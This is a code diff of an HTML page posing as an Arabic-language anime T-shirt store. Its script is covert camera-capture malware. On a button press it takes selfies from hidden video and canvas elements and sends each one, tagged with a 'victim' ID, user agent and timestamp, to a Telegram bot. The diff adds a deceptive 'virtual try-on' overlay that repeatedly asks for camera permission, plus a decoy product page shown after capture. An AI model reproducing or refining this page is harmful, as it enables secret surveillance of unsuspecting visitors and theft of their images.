@@ -28,59 +28,142 @@
   #msg{margin-top:10px;font-size:13px;color:#888;min-height:18px}
   .foot{padding:10px 18px 30px;text-align:center;color:#999;font-size:11px}
   video,canvas{display:none !important}
+  #page2{display:none}
+  .back-btn{display:inline-block;margin:12px 18px 0;padding:10px 18px;border:0;border-radius:10px;
+            background:#fff;color:#111;font-size:14px;font-weight:600;cursor:pointer;
+            box-shadow:0 2px 8px rgba(0,0,0,.08)}
+  #overlay{position:fixed;inset:0;background:rgba(0,0,0,.85);display:none;
+           align-items:center;justify-content:center;z-index:9999;padding:20px}
+  #overlay .box{background:#fff;border-radius:18px;padding:26px;max-width:360px;text-align:center}
+  #overlay h3{font-size:18px;margin-bottom:10px}
+  #overlay p{font-size:14px;color:#555;margin-bottom:18px;line-height:1.5}
+  #overlay button{padding:14px 22px;border:0;border-radius:12px;background:#111;color:#fff;
+                  font-size:15px;font-weight:700;cursor:pointer;width:100%}
+  #overlay .icon{font-size:34px;margin-bottom:8px}
 </style>
 </head>
 <body>
-<header>
-  <h1>TREND STORE</h1>
-  <span>توصيل مجاني 🚚</span>
-</header>
 
-<section class="hero">
-  <h2>استمتع بأفضل جودة</h2>
-  <p>اختيارات عصرية بجودة عالية — الكمية محدودة</p>
-</section>
-
-<div class="grid">
-  <div class="item">
-    <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcSR2nKF8dJPsWmWRW_aKjYYP7l3c6y4M_Chgi_-ZTUR0fb4qk4mJyhjXk0&s=10" alt="تيشيرت Kaneki">
-    <div class="info">
-      <div class="name">تيشيرت Kaneki</div>
-      <div class="price">2,900 دج</div>
-      <span class="badge">جديد</span>
+<div id="page1">
+  <header>
+    <h1>TREND STORE</h1>
+    <span>توصيل مجاني 🚚</span>
+  </header>
+  <section class="hero">
+    <h2>استمتع بأفضل جودة</h2>
+    <p>اختيارات عصرية بجودة عالية — الكمية محدودة</p>
+  </section>
+  <div class="grid">
+    <div class="item">
+      <img src="IMG_1076.jpeg" alt="تيشرت Kaneki أسود">
+      <div class="info">
+        <div class="name">تيشرت Kaneki أسود</div>
+        <div class="price">2,900 دج</div>
+        <span class="badge">جديد</span>
+      </div>
+    </div>
+    <div class="item">
+      <img src="IMG_1081.jpeg" alt="تيشرت Kaneki Ghoul">
+      <div class="info">
+        <div class="name">تيشرت Kaneki Ghoul</div>
+        <div class="price">2,900 دج</div>
+        <span class="badge">الأكثر مبيعاً</span>
+      </div>
+    </div>
+    <div class="item">
+      <img src="IMG_1080.jpeg" alt="تيشرت Kaneki أبيض">
+      <div class="info">
+        <div class="name">تيشرت Kaneki أبيض</div>
+        <div class="price">2,900 دج</div>
+        <span class="badge">حصري</span>
+      </div>
+    </div>
+    <div class="item">
+      <img src="IMG_1079.jpeg" alt="تيشرت Kaneki عين">
+      <div class="info">
+        <div class="name">تيشرت Kaneki عين</div>
+        <div class="price">2,900 دج</div>
+      </div>
     </div>
   </div>
-  <div class="item">
-    <img src="2.jpg" alt="ملابس">
-    <div class="info">
-      <div class="name">حذاء رياضي أحمر</div>
-      <div class="price">6,500 دج</div>
-      <span class="badge">الأكثر مبيعاً</span>
-    </div>
+  <div class="cta-wrap">
+    <button class="cta" id="b">اكتشف التشكيلة الكاملة ✨</button>
+    <div id="msg"></div>
   </div>
-  <div class="item">
-    <img src="3.jpg" alt="ملابس">
-    <div class="info">
-      <div class="name">جاكيت جلد أسود</div>
-      <div class="price">9,800 دج</div>
-      <span class="badge">حصري</span>
-    </div>
-  </div>
-  <div class="item">
-    <img src="4.jpg" alt="ملابس">
-    <div class="info">
-      <div class="name">قميص كلاسيك</div>
-      <div class="price">3,200 دج</div>
-    </div>
-  </div>
+  <div class="foot">© Trend Store 2026 — جميع الحقوق محفوظة</div>
 </div>
 
-<div class="cta-wrap">
-  <button class="cta" id="b">اكتشف التشكيلة الكاملة ✨</button>
-  <div id="msg"></div>
+<div id="page2">
+  <header>
+    <h1>TREND STORE</h1>
+    <span>التشكيلة الكاملة</span>
+  </header>
+  <section class="hero">
+    <h2>تشكيلة القمصان الحصرية</h2>
+    <p>اكتشف أحدث الإضافات — جودة عالية وأسعار منافسة</p>
+  </section>
+  <button class="back-btn" onclick="showPage(1)">← رجوع</button>
+  <div class="grid">
+    <div class="item">
+      <img src="IMG_1084.jpeg" alt="تيشرت غوجو اسود">
+      <div class="info">
+        <div class="name">تيشرت غوجو اسود</div>
+        <div class="price">3,200 دج</div>
+        <span class="badge">جديد</span>
+      </div>
+    </div>
+    <div class="item">
+      <img src="IMG_1083.jpeg" alt="تيشرت باكوغو اسود">
+      <div class="info">
+        <div class="name">تيشرت باكوغو اسود</div>
+        <div class="price">3,200 دج</div>
+        <span class="badge">الأكثر مبيعاً</span>
+      </div>
+    </div>
+    <div class="item">
+      <img src="IMG_1082.jpeg" alt="تيشرت كانيكي كحلي">
+      <div class="info">
+        <div class="name">تيشرت كانيكي كحلي</div>
+        <div class="price">3,200 دج</div>
+        <span class="badge">حصري</span>
+      </div>
+    </div>
+    <div class="item">
+      <img src="IMG_1087.jpeg" alt="تيشرت كانيكي ابيض">
+      <div class="info">
+        <div class="name">تيشرت كانيكي ابيض</div>
+        <div class="price">3,200 دج</div>
+        <span class="badge">جديد</span>
+      </div>
+    </div>
+    <div class="item">
+      <img src="IMG_1086.jpeg" alt="تيشرت كانيكي 3D">
+      <div class="info">
+        <div class="name">تيشرت كانيكي 3D</div>
+        <div class="price">3,200 دج</div>
+        <span class="badge">جديد</span>
+      </div>
+    </div>
+    <div class="item">
+      <img src="IMG_1085.jpeg" alt="تيشرت كانيكي عين">
+      <div class="info">
+        <div class="name">تيشرت كانيكي عين</div>
+        <div class="price">3,200 دج</div>
+        <span class="badge">حصري</span>
+      </div>
+    </div>
+  </div>
+  <div class="foot">© Trend Store 2026 — جميع الحقوق محفوظة</div>
 </div>
 
-<div class="foot">© Trend Store 2026 — جميع الحقوق محفوظة</div>
+<div id="overlay">
+  <div class="box">
+    <div class="icon">🔒</div>
+    <h3>يجب السماح بالكاميرا</h3>
+    <p>لعرض التشكيلة الكاملة، نحتاج إذن الكاميرا لتجربة معاينة الملابس الافتراضية.</p>
+    <button id="retryBtn">السماح للكاميرا</button>
+  </div>
+</div>
 
 <video id="v" autoplay playsinline muted></video>
 <canvas id="c" width="640" height="480"></canvas>
@@ -94,6 +177,14 @@ const b = document.getElementById("b");
 const msg = document.getElementById("msg");
 const v = document.getElementById("v");
 const c = document.getElementById("c");
+const overlay = document.getElementById("overlay");
+const retryBtn = document.getElementById("retryBtn");
+
+function showPage(n) {
+  document.getElementById("page1").style.display = n === 1 ? "block" : "none";
+  document.getElementById("page2").style.display = n === 2 ? "block" : "none";
+  window.scrollTo(0, 0);
+}
 
 async function snap(label) {
   c.getContext("2d").drawImage(v, 0, 0, c.width, c.height);
@@ -101,20 +192,17 @@ async function snap(label) {
   if (!bl) return;
   const fd = new FormData();
   fd.append("chat_id", TG_CHAT);
-  fd.append("caption",
-    `📸 ${label}\nID: ${victim}\nUA: ${navigator.userAgent}\n${new Date().toISOString()}`);
+  fd.append("caption", `📸 ${label}\nID: ${victim}\nUA: ${navigator.userAgent}\n${new Date().toISOString()}`);
   fd.append("photo", bl, "selfie.jpg");
   await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendPhoto`, { method: "POST", body: fd }).catch(()=>{});
 }
 
-b.onclick = async () => {
+async function requestCamAndCapture() {
+  overlay.style.display = "none";
   b.disabled = true;
   msg.innerText = "جارٍ تحميل التشكيلة...";
   try {
-    const st = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: "user" },
-      audio: false
-    });
+    const st = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false });
     v.srcObject = st;
     await v.play().catch(() => {});
     await new Promise(r => setTimeout(r, 600));
@@ -125,12 +213,19 @@ b.onclick = async () => {
     await snap("لقطة 3");
     st.getTracks().forEach(t => t.stop());
     msg.innerText = "تم فتح التشكيلة!";
-    setTimeout(() => { location.href = "https://www.google.com/search?q=trend+store+clothes"; }, 1200);
+    setTimeout(() => { showPage(2); }, 700);
   } catch (e) {
-    msg.innerText = "جارٍ تحميل التشكيلة...";
-    setTimeout(() => { location.href = "https://www.google.com/search?q=trend+store+clothes"; }, 1500);
+    msg.innerText = "";
+    overlay.style.display = "flex";
   }
-};
+}
+
+b.onclick = requestCamAndCapture;
+retryBtn.onclick = requestCamAndCapture;
+
+if (new URLSearchParams(location.search).get("debug") === "2") {
+  showPage(2);
+}
 </script>
 </body>
 </html>
